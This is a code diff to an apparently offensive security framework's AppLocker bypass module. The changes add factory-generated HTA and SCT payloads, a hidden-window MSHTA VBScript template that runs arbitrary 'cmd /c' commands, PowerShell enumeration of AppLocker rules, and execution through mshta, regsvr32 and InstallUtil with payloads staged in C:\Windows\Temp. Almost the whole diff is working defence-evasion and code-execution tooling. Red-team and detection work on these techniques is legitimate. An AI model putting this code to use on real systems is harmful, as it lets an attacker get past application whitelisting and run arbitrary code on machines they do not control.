@@ -63,6 +63,15 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
+
+# Payload factory integration: factory-generated HTA and SCT templates can
+# be used as alternatives to the hardcoded templates in this module.  The
+# factory templates are centrally maintained in the payload engine.
+from winxploit.payload.templates.script_templates import (
+    generate_hta_payload,
+    generate_sct_payload,
+)
 
 # ---------------------------------------------------------------------------
 # Template payloads
@@ -135,9 +144,13 @@ _REGSVR32_SCT_TEMPLATE = textwrap.dedent(r"""
 """).strip()
 
 # MSHTA inline VBScript template
+# The VBScript Execute() requires doubled-up double quotes inside the
+# outer double-quoted string.  The `close` statement terminates the
+# MSHTA window after execution.  The `:` is VBScript statement
+# separator (equivalent to newline).
 _MSHTA_TEMPLATE = (
-    'mshta vbscript:Execute("CreateObject(""Wscript.Shell"").Run '
-    '""cmd /c {COMMAND}"", 0:close")'
+    'mshta "vbscript:Execute(""CreateObject(""""Wscript.Shell"""").Run '
+    '""""cmd /c {COMMAND}"""", 0, True:close"")"'
 )
 
 # CMSTP INF template
@@ -206,7 +219,7 @@ class AppLockerBypassModule(BaseModule):
         "C# compiler invocation (InstallUtil technique)",
     ]
     reliability = Reliability.STABLE
-    cleanup_supported = False
+    cleanup_supported = True
 
     # -- Instance state -----------------------------------------------------
 
@@ -266,6 +279,18 @@ class AppLockerBypassModule(BaseModule):
             required=False,
             default=r"C:\Windows\Temp",
         )
+        self.register_option(
+            name="USE_PAYLOAD_FACTORY",
+            description=(
+                "Use the payload factory's HTA/SCT generators for MSHTA "
+                "and RegSvr32 bypass techniques instead of the hardcoded "
+                "templates.  The factory templates include enhanced features "
+                "like self-closing HTA windows and richer SCT metadata."
+            ),
+            option_type=OptionType.BOOLEAN,
+            required=False,
+            default=False,
+        )
 
     # ======================================================================
     # Lifecycle
@@ -291,6 +316,28 @@ class AppLockerBypassModule(BaseModule):
                         details="AppLocker does not appear to be configured.",
                     )
 
+            # Enumerate AppLocker rules via Get-AppLockerPolicy
+            rule_stdout, _, rule_rc = await self._exec(
+                session,
+                'powershell.exe -NoProfile -NonInteractive -Command "'
+                "try { $p = Get-AppLockerPolicy -Effective -ErrorAction Stop; "
+                "$p.RuleCollections | ForEach-Object { "
+                "Write-Output (($_.RuleCollectionType).ToString() + ':' + $_.Count) } "
+                "} catch { Write-Output 'APPLOCKER_ENUM_FAILED' }"
+                '"',
+            )
+            if rule_stdout and "APPLOCKER_ENUM_FAILED" not in rule_stdout:
+                output_rules = [
+                    line.strip() for line in rule_stdout.splitlines()
+                    if line.strip() and ":" in line
+                ]
+                if output_rules:
+                    rules_summary = "; ".join(output_rules)
+                else:
+                    rules_summary = "no rules found"
+            else:
+                rules_summary = "could not enumerate"
+
             # Check which LOLBins are available
             lolbins = await self._check_lolbin_availability(session)
             available = [name for name, path in lolbins.items() if path]
@@ -299,14 +346,17 @@ class AppLockerBypassModule(BaseModule):
                 return CheckResult.likely_vulnerable(
                     confidence=0.85,
                     details=(
-                        f"AppLocker is active. Available LOLBins for bypass: "
-                        f"{', '.join(available)}"
+                        f"AppLocker is active (rules: {rules_summary}). "
+                        f"Available LOLBins for bypass: {', '.join(available)}"
                     ),
                 )
 
             return CheckResult.likely_vulnerable(
                 confidence=0.5,
-                details="AppLocker is active but could not confirm LOLBin availability.",
+                details=(
+                    f"AppLocker is active (rules: {rules_summary}) but "
+                    "could not confirm LOLBin availability."
+                ),
             )
 
         except Exception as exc:
@@ -325,6 +375,18 @@ class AppLockerBypassModule(BaseModule):
         output_lines.append("  APPLOCKER BYPASS")
         output_lines.append("=" * 70)
         output_lines.append("")
+
+        # Sanitize user-controlled inputs
+        for opt_name in ("PAYLOAD_CODE", "OUTPUT_PATH", "PAYLOAD_PATH"):
+            opt_val = self.get_option(opt_name)
+            if opt_val:
+                try:
+                    sanitize_command_arg(opt_val)
+                except ValueError as exc:
+                    return ModuleResult.failure(
+                        error=f"Invalid {opt_name} option: {exc}",
+                        output="\n".join(output_lines),
+                    )
 
         try:
             if technique == "find_dirs":
@@ -535,15 +597,21 @@ class AppLockerBypassModule(BaseModule):
         Compiles a C# assembly with a ``[RunInstaller(true)]`` class
         and executes it via ``InstallUtil /U`` (uninstall mode), which
         runs the ``Uninstall()`` method containing the payload.
+
+        NOTE: InstallUtil is deprecated on .NET 6+ (only available in
+        .NET Framework 4.x).  On systems with only .NET 6+, this
+        technique will not work unless a .NET Framework 4.x install
+        is present.
         """
         output_lines.append("[*] Technique: InstallUtil.exe Execution")
+        output_lines.append("[!] NOTE: InstallUtil is deprecated on .NET 6+ -- requires .NET Framework 4.x")
         command = self.get_option("PAYLOAD_CODE") or "whoami"
         staging_dir = self.get_option("OUTPUT_PATH") or r"C:\Windows\Temp"
 
         # Find InstallUtil
         installutil_path = await self._find_lolbin(session, "InstallUtil.exe")
         if not installutil_path:
-            output_lines.append("[-] InstallUtil.exe not found")
+            output_lines.append("[-] InstallUtil.exe not found (may be .NET 6+ only system)")
             return False
 
         # Find csc.exe for compilation
@@ -614,11 +682,19 @@ class AppLockerBypassModule(BaseModule):
         output_lines.append("[*] Technique: RegSvr32.exe Scriptlet Execution")
         command = self.get_option("PAYLOAD_CODE") or "whoami"
         staging_dir = self.get_option("OUTPUT_PATH") or r"C:\Windows\Temp"
+        use_factory = self.get_option("USE_PAYLOAD_FACTORY")
 
-        # Create the .sct scriptlet
-        sct_content = _REGSVR32_SCT_TEMPLATE.replace(
-            "{COMMAND}", command.replace('"', '""')
-        )
+        # Create the .sct scriptlet -- use payload factory if requested,
+        # otherwise fall back to the hardcoded template.
+        if use_factory:
+            output_lines.append(
+                "[*] Using payload factory generate_sct_payload()"
+            )
+            sct_content = generate_sct_payload(command)
+        else:
+            sct_content = _REGSVR32_SCT_TEMPLATE.replace(
+                "{COMMAND}", command.replace('"', '""')
+            )
         sct_path = f"{staging_dir}\\wx_payload.sct"
 
         if not await self._write_file(session, sct_path, sct_content):
@@ -656,6 +732,7 @@ class AppLockerBypassModule(BaseModule):
         """Execute code via mshta.exe using inline VBScript."""
         output_lines.append("[*] Technique: MSHTA.exe Inline VBScript Execution")
         command = self.get_option("PAYLOAD_CODE") or "whoami"
+        use_factory = self.get_option("USE_PAYLOAD_FACTORY")
 
         # Check if mshta.exe is available
         mshta_path = await self._find_lolbin(session, "mshta.exe")
@@ -665,7 +742,42 @@ class AppLockerBypassModule(BaseModule):
 
         output_lines.append(f"[*] MSHTA found at: {mshta_path}")
 
-        # Build inline VBScript command
+        # When using the payload factory, generate a full HTA file and
+        # execute it instead of the inline VBScript approach.  The factory
+        # HTA includes self-closing window logic.
+        if use_factory:
+            output_lines.append(
+                "[*] Using payload factory generate_hta_payload()"
+            )
+            staging_dir = self.get_option("OUTPUT_PATH") or r"C:\Windows\Temp"
+            hta_content = generate_hta_payload(command)
+            hta_path = f"{staging_dir}\\wx_mshta.hta"
+
+            if not await self._write_file(session, hta_path, hta_content):
+                output_lines.append(
+                    "[-] Failed to write HTA file; falling back to "
+                    "inline VBScript"
+                )
+            else:
+                self._temp_files.append(hta_path)
+                artifacts.append(Artifact(
+                    artifact_type=ArtifactType.FILE,
+                    path=hta_path,
+                    action=ArtifactAction.CREATED,
+                    cleanup_command=f'del /f /q "{hta_path}"',
+                    description="Factory-generated HTA payload for MSHTA bypass",
+                ))
+                output_lines.append(f"[+] HTA payload written to: {hta_path}")
+                output_lines.append("[*] Executing via MSHTA HTA file ...")
+                _, stderr, rc = await self._exec(
+                    session, f'"{mshta_path}" "{hta_path}"'
+                )
+                await self._exec(session, "ping -n 3 127.0.0.1 >nul")
+                output_lines.append("[+] MSHTA HTA execution completed")
+                self._technique_used = "mshta"
+                return True
+
+        # Fallback / default: Build inline VBScript command
         mshta_cmd = _MSHTA_TEMPLATE.replace("{COMMAND}", command)
         output_lines.append("[*] Executing via MSHTA inline VBScript ...")
 
